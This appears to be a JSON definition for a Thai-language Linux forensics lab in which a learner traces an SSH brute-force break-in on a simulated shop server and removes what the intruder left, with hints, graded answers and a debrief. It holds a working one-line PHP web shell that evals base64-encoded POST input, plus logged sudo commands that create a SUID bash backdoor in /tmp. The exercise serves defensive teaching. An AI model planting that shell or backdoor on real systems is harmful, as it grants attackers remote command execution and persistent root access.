@@ -1,0 +1,365 @@
+{
+ "id": "A1-L02",
+ "module": "A1",
+ "level": "กลาง",
+ "minutes": 30,
+ "learner": "somchai",
+ "title": "ล่าร่องรอยหลังเว็บเซิร์ฟเวอร์ถูกบุก",
+ "story": "ตี 3 ระบบ monitoring แจ้งว่ามีการ login ผิดจำนวนมากที่ shop-server คุณเป็นแอดมินที่ถูกปลุกมาตรวจ งานคือไล่หาว่าใครเข้ามา เข้ามาได้อย่างไร ทิ้งอะไรไว้ แล้วปิดช่องทางเหล่านั้น ใช้ทักษะจากบท A1: find, grep, pipe, sort, uniq, สิทธิ์พิเศษ SUID และ sudo (บัญชีของคุณอยู่ในกลุ่ม sudo และ adm) ชื่อผู้ใช้คือชื่อบัญชีเว็บแอปของคุณ รหัสผ่านเซิร์ฟเวอร์คือ Admin#2026 ที่อยู่ IP ในโจทย์เป็นช่วงที่สงวนไว้สำหรับตัวอย่าง ไม่ใช่เครื่องจริง",
+ "host": "shop-server",
+ "login": true,
+ "umask": "022",
+ "groups": {
+  "somchai": 1000,
+  "nong": 1001,
+  "sudo": 27,
+  "adm": 4,
+  "www-data": 33
+ },
+ "users": {
+  "somchai": {
+   "uid": 1000,
+   "primary": "somchai",
+   "groups": [
+    "sudo",
+    "adm"
+   ],
+   "home": "/home/somchai"
+  },
+  "nong": {
+   "uid": 1001,
+   "primary": "nong",
+   "groups": [],
+   "home": "/home/nong"
+  },
+  "www-data": {
+   "uid": 33,
+   "primary": "www-data",
+   "groups": [],
+   "home": "/var/www"
+  }
+ },
+ "passwords": {
+  "somchai": "Admin#2026",
+  "root": "not-given",
+  "nong": "nong-secret",
+  "www-data": "x"
+ },
+ "start": {
+  "user": "somchai",
+  "cwd": "/home/somchai"
+ },
+ "files": [
+  {
+   "path": "/etc/passwd",
+   "owner": "root",
+   "mode": "644",
+   "content": "root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nsomchai:x:1000:1000:Somchai:/home/somchai:/bin/bash\nnong:x:1001:1001:Nong (sales):/home/nong:/bin/bash\n"
+  },
+  {
+   "path": "/var/log/auth.log",
+   "owner": "root",
+   "group": "adm",
+   "mode": "640",
+   "content": "2026-12-05T03:02:18.711097+07:00 shop-server sshd[1675]: Failed password for root from 203.0.113.45 port 63255 ssh2\n2026-12-05T03:02:25.325127+07:00 shop-server sshd[1507]: Failed password for admin from 203.0.113.45 port 35632 ssh2\n2026-12-05T03:02:32.554710+07:00 shop-server sshd[4625]: Failed password for ubuntu from 203.0.113.45 port 34578 ssh2\n2026-12-05T03:02:39.352353+07:00 shop-server sshd[1943]: Failed password for test from 203.0.113.45 port 57821 ssh2\n2026-12-05T03:02:46.161981+07:00 shop-server sshd[7973]: Failed password for oracle from 203.0.113.45 port 38113 ssh2\n2026-12-05T03:02:46.334083+07:00 shop-server CRON[1900]: pam_unix(cron:session): session closed for user root\n2026-12-05T03:02:53.761259+07:00 shop-server sshd[6339]: Failed password for root from 203.0.113.45 port 34054 ssh2\n2026-12-05T03:03:00.705136+07:00 shop-server sshd[5996]: Failed password for root from 203.0.113.45 port 55996 ssh2\n2026-12-05T03:03:07.151998+07:00 shop-server sshd[3011]: Failed password for admin from 203.0.113.45 port 33052 ssh2\n2026-12-05T03:03:14.683705+07:00 shop-server sshd[8232]: Failed password for root from 203.0.113.45 port 38727 ssh2\n2026-12-05T03:03:21.403677+07:00 shop-server sshd[4633]: Failed password for admin from 203.0.113.45 port 39453 ssh2\n2026-12-05T03:03:28.666950+07:00 shop-server sshd[2164]: Failed password for ubuntu from 203.0.113.45 port 50216 ssh2\n2026-12-05T03:03:35.687472+07:00 shop-server sshd[7885]: Failed password for test from 203.0.113.45 port 41844 ssh2\n2026-12-05T03:03:42.208061+07:00 shop-server sshd[5964]: Failed password for oracle from 203.0.113.45 port 42312 ssh2\n2026-12-05T03:03:49.490487+07:00 shop-server sshd[1998]: Failed password for root from 203.0.113.45 port 34114 ssh2\n2026-12-05T03:03:49.691783+07:00 shop-server CRON[1900]: pam_unix(cron:session): session closed for user root\n2026-12-05T03:03:56.162496+07:00 shop-server sshd[6270]: Failed password for root from 203.0.113.45 port 43497 ssh2\n2026-12-05T03:04:03.620528+07:00 shop-server sshd[6773]: Failed password for admin from 203.0.113.45 port 64846 ssh2\n2026-12-05T03:04:10.548363+07:00 shop-server sshd[7567]: Failed password for root from 203.0.113.45 port 50587 ssh2\n2026-12-05T03:04:17.588218+07:00 shop-server sshd[5996]: Failed password for admin from 203.0.113.45 port 59699 ssh2\n2026-12-05T03:04:24.479146+07:00 shop-server sshd[3655]: Failed password for ubuntu from 203.0.113.45 port 46280 ssh2\n2026-12-05T03:04:31.932967+07:00 shop-server sshd[2672]: Failed password for test from 203.0.113.45 port 45997 ssh2\n2026-12-05T03:04:38.185831+07:00 shop-server sshd[5905]: Failed password for oracle from 203.0.113.45 port 49677 ssh2\n2026-12-05T03:04:45.650708+07:00 shop-server sshd[5255]: Failed password for root from 203.0.113.45 port 52510 ssh2\n2026-12-05T03:04:52.864878+07:00 shop-server sshd[4876]: Failed password for root from 203.0.113.45 port 48870 ssh2\n2026-12-05T03:04:52.738539+07:00 shop-server CRON[1900]: pam_unix(cron:session): session closed for user root\n2026-12-05T03:04:59.176756+07:00 shop-server sshd[2167]: Failed password for admin from 203.0.113.45 port 63550 ssh2\n2026-12-05T03:05:06.538433+07:00 shop-server sshd[2551]: Failed password for root from 203.0.113.45 port 52416 ssh2\n2026-12-05T03:05:13.259367+07:00 shop-server sshd[8845]: Failed password for admin from 203.0.113.45 port 62044 ssh2\n2026-12-05T03:05:20.542182+07:00 shop-server sshd[1521]: Failed password for ubuntu from 203.0.113.45 port 35086 ssh2\n2026-12-05T03:05:27.901710+07:00 shop-server sshd[5771]: Failed password for test from 203.0.113.45 port 50561 ssh2\n2026-12-05T03:05:34.456644+07:00 shop-server sshd[6895]: Failed password for oracle from 203.0.113.45 port 52949 ssh2\n2026-12-05T03:05:41.723241+07:00 shop-server sshd[5268]: Failed password for root from 203.0.113.45 port 59897 ssh2\n2026-12-05T03:05:48.172103+07:00 shop-server sshd[8081]: Failed password for root from 203.0.113.45 port 36133 ssh2\n2026-12-05T03:20:00.383051+07:00 shop-server sshd[5083]: Failed password for root from 198.51.100.7 port 34259 ssh2\n2026-12-05T03:21:13.163616+07:00 shop-server sshd[7189]: Failed password for root from 198.51.100.7 port 50290 ssh2\n2026-12-05T03:22:26.778563+07:00 shop-server sshd[5934]: Failed password for root from 198.51.100.7 port 59205 ssh2\n2026-12-05T03:23:39.398420+07:00 shop-server sshd[7070]: Failed password for root from 198.51.100.7 port 55283 ssh2\n2026-12-05T03:24:52.801133+07:00 shop-server sshd[4042]: Failed password for root from 198.51.100.7 port 31478 ssh2\n2026-12-05T03:25:05.584122+07:00 shop-server sshd[4111]: Failed password for root from 198.51.100.7 port 41013 ssh2\n2026-12-05T03:41:17.740595+07:00 shop-server sshd[2159]: Accepted password for nong from 203.0.113.45 port 62354 ssh2\n2026-12-05T03:41:18.161818+07:00 shop-server systemd-logind[701]: New session 42 of user nong.\n2026-12-05T03:44:02.328807+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/usr/bin/cp /bin/bash /tmp/.hidden/bash\n2026-12-05T03:44:40.905550+07:00 shop-server sudo:     nong : TTY=pts/0 ; PWD=/home/nong ; USER=root ; COMMAND=/bin/chmod u+s /tmp/.hidden/bash\n2026-12-05T03:47:09.401394+07:00 shop-server systemd-logind[701]: Session 42 logged out. Waiting for processes to exit.\n2026-12-05T08:58:10.439563+07:00 shop-server sshd[8964]: Failed password for somchai from 192.168.1.20 port 39886 ssh2\n2026-12-05T08:58:31.514002+07:00 shop-server sshd[6532]: Failed password for somchai from 192.168.1.20 port 33164 ssh2\n2026-12-05T08:58:52.175954+07:00 shop-server sshd[7927]: Accepted password for somchai from 192.168.1.20 port 36168 ssh2\n2026-12-05T09:00:01.483452+07:00 shop-server CRON[2210]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)\n"
+  },
+  {
+   "path": "/home/somchai",
+   "type": "d",
+   "owner": "somchai",
+   "mode": "750"
+  },
+  {
+   "path": "/home/somchai/notes.txt",
+   "owner": "somchai",
+   "mode": "644",
+   "content": "ตรวจ: auth.log, SUID, web root\n"
+  },
+  {
+   "path": "/home/nong",
+   "type": "d",
+   "owner": "nong",
+   "mode": "750"
+  },
+  {
+   "path": "/var/www/html/index.php",
+   "owner": "www-data",
+   "mode": "644",
+   "content": "<?php echo 'Welcome to the shop'; ?>\n"
+  },
+  {
+   "path": "/var/www/html/config.php",
+   "owner": "www-data",
+   "mode": "640",
+   "content": "<?php $db_pass = getenv('DB_PASS'); ?>\n"
+  },
+  {
+   "path": "/var/www/html/uploads",
+   "type": "d",
+   "owner": "www-data",
+   "mode": "777"
+  },
+  {
+   "path": "/var/www/html/uploads/photo1.jpg",
+   "owner": "www-data",
+   "mode": "644",
+   "content": "(JPEG data)\n"
+  },
+  {
+   "path": "/var/www/html/uploads/photo2.jpg",
+   "owner": "www-data",
+   "mode": "644",
+   "content": "(JPEG data)\n"
+  },
+  {
+   "path": "/var/www/html/uploads/.img.php",
+   "owner": "www-data",
+   "mode": "666",
+   "content": "<?php if(isset($_POST['c'])){ eval(base64_decode($_POST['c'])); } ?>\n"
+  },
+  {
+   "path": "/tmp",
+   "type": "d",
+   "owner": "root",
+   "mode": "1777"
+  },
+  {
+   "path": "/tmp/.hidden",
+   "type": "d",
+   "owner": "root",
+   "mode": "755"
+  },
+  {
+   "path": "/tmp/.hidden/bash",
+   "owner": "root",
+   "mode": "4755",
+   "content": "(ไฟล์ไบนารีจำลองของ bash — lab ไม่มีโปรแกรมจริง)\n"
+  },
+  {
+   "path": "/usr/bin/passwd",
+   "owner": "root",
+   "mode": "4755",
+   "content": "(binary)\n"
+  },
+  {
+   "path": "/usr/bin/sudo",
+   "owner": "root",
+   "mode": "4755",
+   "content": "(binary)\n"
+  },
+  {
+   "path": "/usr/bin/su",
+   "owner": "root",
+   "mode": "4755",
+   "content": "(binary)\n"
+  },
+  {
+   "path": "/usr/bin/mount",
+   "owner": "root",
+   "mode": "4755",
+   "content": "(binary)\n"
+  },
+  {
+   "path": "/usr/bin/chsh",
+   "owner": "root",
+   "mode": "4755",
+   "content": "(binary)\n"
+  },
+  {
+   "path": "/usr/bin/ls",
+   "owner": "root",
+   "mode": "755",
+   "content": "(binary)\n"
+  },
+  {
+   "path": "/root",
+   "type": "d",
+   "owner": "root",
+   "mode": "700"
+  }
+ ],
+ "goals": [
+  {
+   "id": "g0",
+   "text": "login เข้าเซิร์ฟเวอร์ (รหัสผ่าน Admin#2026)",
+   "check": {
+    "type": "loggedIn"
+   },
+   "hints": [
+    "พิมพ์ชื่อบัญชีของคุณที่ login:",
+    "จากนั้นรหัสผ่าน Admin#2026",
+    "ชื่อ = ชื่อที่คุณ login เว็บแอป"
+   ]
+  },
+  {
+   "id": "g1",
+   "text": "หาไฟล์ที่มี SUID ทั้งระบบ (find ... -perm -4000)",
+   "check": {
+    "type": "ran",
+    "re": "^(sudo\\s+)?find\\s+/.*-perm\\s+[-/]?4000"
+   },
+   "hints": [
+    "find / แล้วตามด้วยเงื่อนไข",
+    "-perm -4000 คือบิต setuid ถูกเปิด และอย่าลืม -type f",
+    "find / -perm -4000 -type f 2>/dev/null"
+   ]
+  },
+  {
+   "id": "q1",
+   "text": "คำถาม: ในรายการ SUID มี 1 ไฟล์ที่ผิดที่ผิดทาง path เต็มคืออะไร",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "/tmp/.hidden/bash"
+    ]
+   },
+   "hints": [
+    "ไฟล์ SUID ปกติอยู่ใน /usr/bin",
+    "โปรแกรมระบบไม่ควรอยู่ใน /tmp และโฟลเดอร์ซ่อน",
+    "อยู่ใต้ /tmp ในโฟลเดอร์ที่ขึ้นต้นด้วยจุด"
+   ]
+  },
+  {
+   "id": "g2",
+   "text": "นับ login ที่ล้มเหลวใน /var/log/auth.log ด้วย grep",
+   "check": {
+    "type": "ran",
+    "re": "grep.*Failed"
+   },
+   "hints": [
+    "grep ค้นข้อความ ใช้ -c นับบรรทัดที่ตรง",
+    "ค้นคำว่า Failed password",
+    "grep -c 'Failed password' /var/log/auth.log"
+   ]
+  },
+  {
+   "id": "q2",
+   "text": "คำถาม: มี 'Failed password' ทั้งหมดกี่บรรทัด",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "39"
+    ]
+   },
+   "hints": [
+    "ใช้ผลจาก grep -c",
+    "ถ้าไฟล์อ่านไม่ได้ ตรวจว่าคุณอยู่กลุ่ม adm (id)",
+    "ตัวเลขสองหลัก ระหว่าง 30–50"
+   ]
+  },
+  {
+   "id": "g3",
+   "text": "สรุปจำนวนครั้งต่อ IP ด้วย pipeline: grep | cut | sort | uniq -c",
+   "check": {
+    "type": "ran",
+    "re": "uniq\\s+-c"
+   },
+   "hints": [
+    "IP อยู่ฟิลด์ที่ 9 เมื่อแบ่งด้วยช่องว่าง",
+    "grep ... | cut -d' ' -f9 | sort | uniq -c",
+    "ปิดท้ายด้วย | sort -rn เพื่อเรียงมากไปน้อย"
+   ]
+  },
+  {
+   "id": "q3",
+   "text": "คำถาม: IP ไหนพยายาม login ผิดมากที่สุด",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "203.0.113.45"
+    ]
+   },
+   "hints": [
+    "ดูบรรทัดบนสุดหลัง sort -rn",
+    "ตัวเลขมากสุดอยู่ที่ราว 30 ครั้ง",
+    "เริ่มต้นด้วย 203."
+   ]
+  },
+  {
+   "id": "q4",
+   "text": "คำถาม: IP นั้น login สำเร็จ (Accepted) ในชื่อบัญชีใด",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "nong"
+    ]
+   },
+   "hints": [
+    "grep Accepted /var/log/auth.log",
+    "ดูบรรทัดที่ IP ตรงกับ IP ผู้โจมตี",
+    "เป็นบัญชีพนักงานขาย"
+   ]
+  },
+  {
+   "id": "g4",
+   "text": "ค้นหา web shell: grep -r หา eval ใน /var/www/html",
+   "check": {
+    "type": "ran",
+    "re": "grep\\s+(-\\w+\\s+)*-?\\w*r\\w*\\s+.*eval"
+   },
+   "hints": [
+    "grep -r ค้นแบบเจาะลงโฟลเดอร์ย่อย ค้นคำว่า eval",
+    "บางไฟล์คุณอ่านไม่ได้จึงมี Permission denied ปิดเสียงรบกวนด้วย 2>/dev/null",
+    "grep -r eval /var/www/html 2>/dev/null"
+   ]
+  },
+  {
+   "id": "q5",
+   "text": "คำถาม: path เต็มของ web shell คืออะไร",
+   "check": {
+    "type": "answer",
+    "accept": [
+     "/var/www/html/uploads/.img.php"
+    ]
+   },
+   "hints": [
+    "ดูผลจาก grep -r",
+    "อยู่ในโฟลเดอร์ที่เว็บให้ผู้ใช้อัปโหลด",
+    "/var/www/html/uploads/.img..."
+   ]
+  },
+  {
+   "id": "g5",
+   "text": "ลบ web shell ออก",
+   "check": {
+    "type": "missing",
+    "path": "/var/www/html/uploads/.img.php"
+   },
+   "hints": [
+    "rm ลบไฟล์ (ใช้ path เต็ม)",
+    "ลองลบดูเลย: โฟลเดอร์ uploads เป็น 777 ใครก็ลบไฟล์ข้างในได้ ทั้งที่ไม่ใช่เจ้าของ นี่คือปัญหาของสิทธิ์ที่หลวม",
+    "rm /var/www/html/uploads/.img.php"
+   ]
+  },
+  {
+   "id": "g6",
+   "text": "ปิด backdoor SUID bash (ลบไฟล์ หรืออย่างน้อยถอดบิต SUID)",
+   "check": {
+    "type": "mode",
+    "path": "/tmp/.hidden/bash",
+    "noBits": "4000",
+    "orMissing": true
+   },
+   "hints": [
+    "ควรลบทิ้ง แต่ถอดบิตก็นับ",
+    "sudo rm หรือ sudo chmod u-s",
+    "sudo rm /tmp/.hidden/bash"
+   ]
+  },
+  {
+   "id": "g7",
+   "text": "แก้โฟลเดอร์ uploads ไม่ให้ใครก็เขียนได้ (ตั้งเป็น 755)",
+   "check": {
+    "type": "mode",
+    "path": "/var/www/html/uploads",
+    "noBits": "002"
+   },
+   "hints": [
+    "สิทธิ์ปัจจุบันคือ 777",
+    "คุณไม่ใช่เจ้าของโฟลเดอร์ (www-data) จึงต้องใช้ sudo",
+    "sudo chmod 755 /var/www/html/uploads"
+   ]
+  }
+ ],
+ "debrief": "สรุปเหตุการณ์: ผู้โจมตีจาก 203.0.113.45 ไล่เดารหัสผ่าน SSH ราว 30 ครั้งและเข้าได้ที่บัญชี nong (รหัสผ่านอ่อน) แล้วใช้ sudo คัดลอก bash ไปไว้ที่ /tmp/.hidden พร้อมเปิดบิต SUID เพื่อกลับมาเป็น root ได้ทุกเมื่อ และมี web shell ใน uploads (777) ที่รันคำสั่งผ่านเว็บ สิ่งที่ต้องรายงานในงานจริง: ไทม์ไลน์ (03:02 เริ่ม brute force, 03:41 เข้าได้, 03:44 สร้าง backdoor), บัญชีที่ถูกยึด (nong ต้องรีเซ็ตรหัสผ่านและตรวจ sudoers), ช่องทางที่ปิดแล้ว, สิ่งที่ยังต้องทำ (บล็อก IP, เปิด key-only SSH และ fail2ban, ตรวจหา persistence อื่น, สืบว่า nong ใช้รหัสผ่านซ้ำที่อื่นหรือไม่)"
+}
